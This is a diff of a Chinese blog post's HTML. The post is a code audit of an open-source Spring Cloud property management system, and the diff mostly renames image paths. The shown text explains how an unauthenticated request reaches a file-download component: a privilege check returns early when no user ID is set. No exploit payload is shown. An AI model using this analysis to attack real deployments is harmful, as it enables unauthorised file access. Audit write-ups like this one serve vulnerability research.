@@ -27,104 +27,104 @@
 <meta property="og:site_name" content="Hai0uBlog">
 <meta property="og:description" content="前言与审计概览目标系统是一套基于 Spring Cloud &#x2F; Spring Boot 微服务架构的开源智慧社区物业管理系统。本次审计围绕项目架构特征展开，覆盖了过滤器拦截机制、文件传输接口、MyBatis SQL 拼接、网关内部转发绕过、越权访问、前端存储型 XSS、多处核心支付业务逻辑缺陷，以及基于 Fastjson 1.2.83 autoType 绕过的远程命令执行（RCE）。 漏">
 <meta property="og:locale" content="zh_CN">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-1.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-2.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-3.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-4.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-1.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-2.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-3.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-4.png">
 <meta property="og:image" content="https://hai0unu11.github.io/images/image-20261210113032761.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-5.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-6.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-7.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-8.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-9.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-10.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-11.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-12.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-13.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-14.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-15.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-16.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-17.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-18.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-19.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-20.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-21.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-22.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-23.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-24.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-25.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-26.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-27.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-28.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-29.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-30.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-31.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-32.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-33.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-34.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-35.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-36.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-37.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-38.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-39.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-40.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-41.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-42.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-43.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-44.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-45.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-46.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-47.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-48.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-49.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-50.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-51.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-52.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-53.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-54.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-55.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-56.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-57.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-58.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-59.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-60.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-61.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-62.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-63.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-64.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-65.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-66.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-67.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-68.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-69.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-70.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-71.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-72.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-73.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-74.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-75.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-76.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-77.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-78.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-79.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-80.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-81.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-82.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-83.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-84.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-85.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-86.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-87.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-88.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-89.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-90.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-91.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-92.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-93.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-94.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-95.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-96.png">
-<meta property="og:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-97.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-5.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-6.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-7.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-8.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-9.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-10.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-11.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-12.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-13.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-14.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-15.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-16.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-17.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-18.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-19.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-20.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-21.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-22.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-23.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-24.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-25.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-26.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-27.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-28.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-29.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-30.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-31.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-32.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-33.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-34.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-35.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-36.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-37.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-38.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-39.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-40.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-41.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-42.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-43.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-44.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-45.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-46.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-47.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-48.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-49.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-50.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-51.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-52.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-53.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-54.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-55.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-56.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-57.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-58.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-59.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-60.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-61.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-62.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-63.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-64.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-65.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-66.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-67.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-68.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-69.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-70.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-71.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-72.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-73.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-74.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-75.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-76.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-77.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-78.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-79.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-80.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-81.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-82.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-83.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-84.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-85.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-86.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-87.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-88.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-89.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-90.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-91.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-92.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-93.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-94.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-95.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-96.png">
+<meta property="og:image" content="https://hai0unu11.github.io/images/audit-97.png">
 <meta property="og:image" content="https://hai0unu11.github.io/images/image-20261214103208882.png">
 <meta property="og:image" content="https://hai0unu11.github.io/images/image-20261214145115380.png">
 <meta property="og:image" content="https://hai0unu11.github.io/images/image-20261211100002475.png">
@@ -136,13 +136,13 @@
 <meta property="og:image" content="https://hai0unu11.github.io/images/image-20261214145808282.png">
 <meta property="og:image" content="https://hai0unu11.github.io/images/image-20261214150007761.png">
 <meta property="article:published_time" content="2026-12-14T08:20:00.000Z">
-<meta property="article:modified_time" content="2026-12-14T08:29:56.046Z">
+<meta property="article:modified_time" content="2026-12-14T08:50:39.033Z">
 <meta property="article:author" content="Hai0u">
 <meta property="article:tag" content="Fastjson">
 <meta property="article:tag" content="SQL注入">
 <meta property="article:tag" content="代码审计">
 <meta name="twitter:card" content="summary">
-<meta name="twitter:image" content="https://hai0unu11.github.io/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-1.png">
+<meta name="twitter:image" content="https://hai0unu11.github.io/images/audit-1.png">
 
 
 <link rel="canonical" href="https://hai0unu11.github.io/2026/12/14/%E6%9F%90%E5%BC%80%E6%BA%90%E7%89%A9%E4%B8%9A%E7%AE%A1%E7%90%86%E7%B3%BB%E7%BB%9F%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1%E5%AE%9E%E6%88%98/">
@@ -319,7 +319,7 @@
       <span class="post-meta-item-text">发表于</span>
       
 
-      <time title="创建时间：2026-12-14 16:20:00 / 修改时间：16:29:56" itemprop="dateCreated datePublished" datetime="2026-12-14T16:20:00+08:00">2026-12-14</time>
+      <time title="创建时间：2026-12-14 16:20:00 / 修改时间：16:50:39" itemprop="dateCreated datePublished" datetime="2026-12-14T16:20:00+08:00">2026-12-14</time>
     </span>
     <span class="post-meta-item">
       <span class="post-meta-item-icon">
@@ -444,13 +444,13 @@
 <p><strong>组件安全评估：</strong> Fastjson 1.2.66～1.2.83 在特定配置与运行环境下，ParserConfig.checkAutoType 的类型校验及类加载路径可能被组合利用。Fastjson 1.2.84 已针对 URL 特殊字符、白名单哈希回验和危险类型缓存等问题进行加固。</p>
 </blockquote>
 <h3 id="1-2-配置与路由前缀排查"><a href="#1-2-配置与路由前缀排查" class="headerlink" title="1.2 配置与路由前缀排查"></a>1.2 配置与路由前缀排查</h3><p>查看配置类时发现部分druid <code>@Bean</code> 配置已被注释未生效：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-1.png" alt="Bean配置注释情况"></p>
+<p><img src="/images/audit-1.png" alt="Bean配置注释情况"></p>
 <p>Swagger 接口文档配置处于启用状态：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-2.png" alt="Swagger启用状态"></p>
+<p><img src="/images/audit-2.png" alt="Swagger启用状态"></p>
 <p>在配置文件中搜索 <code>context-path</code> 确认应用的统一访问前缀：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-3.png" alt="搜索context-path"></p>
+<p><img src="/images/audit-3.png" alt="搜索context-path"></p>
 <p>尝试直接访问部分暴露接口时发现无法直接访问，转向深入分析全局过滤器逻辑：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-4.png" alt="直接访问接口测试"></p>
+<p><img src="/images/audit-4.png" alt="直接访问接口测试"></p>
 <h3 id="1-3-全局过滤器（JwtFilter）拦截机制"><a href="#1-3-全局过滤器（JwtFilter）拦截机制" class="headerlink" title="1.3 全局过滤器（JwtFilter）拦截机制"></a>1.3 全局过滤器（<code>JwtFilter</code>）拦截机制</h3><p>&#x2F;目标系统-master&#x2F;service-api&#x2F;src&#x2F;main&#x2F;java&#x2F;com&#x2F;目标系统&#x2F;api&#x2F;filter&#x2F;JwtFilter.java，在安全过滤器中，重点关注两个核心判断点：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">isExcludedUri(uri); <span class="comment">// 判断当前请求路径是否在匿名放行白名单中</span></span><br><span class="line">Map&lt;String, String&gt; claims = AuthenticationFactory.verifyToken(token); <span class="comment">// 校验 JWT Token 合法性</span></span><br></pre></td></tr></table></figure>
 
@@ -462,258 +462,258 @@
 <h2 id="二、-文件操作漏洞审计"><a href="#二、-文件操作漏洞审计" class="headerlink" title="二、 文件操作漏洞审计"></a>二、 文件操作漏洞审计</h2><h3 id="2-1-未授权任意文件下载"><a href="#2-1-未授权任意文件下载" class="headerlink" title="2.1 未授权任意文件下载"></a>2.1 未授权任意文件下载</h3><p>在白名单放行路径中定位到下载入口 <code>/callComponent/download/getFile/file</code>。跟踪其控制器逻辑，发现其先调用 <code>hasPrivilege</code> 进行鉴权，随后通过 Spring 容器获取名为 <code>getFile</code> 的 Bean 并反射调用其 <code>file</code> 方法：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">hasPrivilege(restTemplate, pd, <span class="string">&quot;/callComponent/download/&quot;</span> + componentCode + <span class="string">&quot;/&quot;</span> + componentMethod);</span><br><span class="line"></span><br><span class="line"><span class="type">Object</span> <span class="variable">componentInstance</span> <span class="operator">=</span> ApplicationContextFactory.getBean(componentCode);</span><br><span class="line"></span><br><span class="line">Assert.notNull(componentInstance, <span class="string">&quot;未找到组件对应的处理类，请确认 &quot;</span> + componentCode);</span><br><span class="line"></span><br><span class="line"><span class="type">Method</span> <span class="variable">cMethod</span> <span class="operator">=</span> componentInstance.getClass().getDeclaredMethod(componentMethod, IPageData.class);</span><br><span class="line"></span><br><span class="line">Assert.notNull(cMethod, <span class="string">&quot;未找到组件对应处理类的方法，请确认 &quot;</span> + componentCode + <span class="string">&quot;方法：&quot;</span> + componentMethod);</span><br><span class="line">responseEntity = (ResponseEntity&lt;Object&gt;) cMethod.invoke(componentInstance, pd);</span><br><span class="line"></span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-5.png" alt="文件下载反射调用入口"></p>
+<p><img src="/images/audit-5.png" alt="文件下载反射调用入口"></p>
 <p>跟进 <code>hasPrivilege</code> 方法，发现当请求未携带登录态（<code>userId</code> 为空）时，方法会直接 <code>return</code> 跳过权限校验：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">if</span> (StringUtil.isEmpty(pd.getUserId())) &#123;</span><br><span class="line">    <span class="keyword">return</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-6.png" alt="hasPrivilege未登录直接返回"></p>
+<p><img src="/images/audit-6.png" alt="hasPrivilege未登录直接返回"></p>
 <p>然后返回上个接口，全局搜索“getFile关键字” 定位到对应的实现类，继续跟进该类的file方法，看到返回调用了getFileSMOImpl.getFile方法：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">return</span> getFileSMOImpl.getFile(newPd);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-7.png" alt="定位getFile组件"></p>
+<p><img src="/images/audit-7.png" alt="定位getFile组件"></p>
 <p>跟进getFile，进入 <code>com.target.api.smo.file.impl.GetFileSMOImpl#getFile</code>，发现其组装参数后调用了 <code>callCenterService</code>：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">ResponseEntity&lt;String&gt; responseEntity = <span class="built_in">this</span>.callCenterService(restTemplate, pd, paramIn.toJSONString(),</span><br><span class="line">apiUrl,</span><br><span class="line">HttpMethod.GET);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-8.png" alt="GetFileSMOImpl调用callCenterService"></p>
+<p><img src="/images/audit-8.png" alt="GetFileSMOImpl调用callCenterService"></p>
 <p>在跟进 <code>com.target.api.smo.DefaultAbstractComponentSMO#callCenterService</code>，发现该方法负责将 <code>communityId</code> 和 <code>fileId</code> 转发给内部服务 <code>file.getFile</code>：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">responseEntity = apiServiceSMOImpl.service(param, headers);</span><br></pre></td></tr></table></figure>
 
